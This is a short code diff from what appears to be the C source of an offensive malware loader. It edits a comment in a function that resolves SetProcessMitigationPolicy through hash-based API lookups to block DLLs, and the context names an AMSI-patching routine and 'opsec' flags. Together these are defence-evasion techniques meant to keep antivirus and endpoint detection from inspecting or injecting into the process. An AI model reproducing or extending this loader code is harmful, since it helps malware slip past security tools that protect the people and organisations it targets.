@@ -155,10 +155,10 @@ static void Loader_PatchAmsi(LOADER_CTX* ctx) {
 static void Loader_BlockDlls(LOADER_CTX* ctx) {
     if (ctx->opsecFlags & OPSEC_FLAG_NO_BLOCKDLLS) return;
 
-    /* Resolve from kernelbase.dll — kernel32.dll has NO EAT entry for
-     * SetProcessMitigationPolicy on Win10/11 (it delay-imports it), so a
-     * kernel32 EAT walk only finds a hash collision into a delay-load null
-     * thunk.  kernelbase.dll is always mapped and exports it for real. */
+    /* Resolve from kernelbase.dll, which holds the real export.  kernel32
+     * also lists SetProcessMitigationPolicy, but only as an API-set forwarder
+     * (api-ms-win-core-processthreads-l1-1-1); going straight to kernelbase
+     * keeps this security-critical call independent of API-set resolution. */
     typedef BOOL (WINAPI *pfnSetProcMitPolicy_t)(DWORD, PVOID, SIZE_T);
     HMODULE hKernelBase = GetModuleHandleH(g_Hash_kernelbase);
     pfnSetProcMitPolicy_t pSetMit = (pfnSetProcMitPolicy_t)GetProcAddressH(
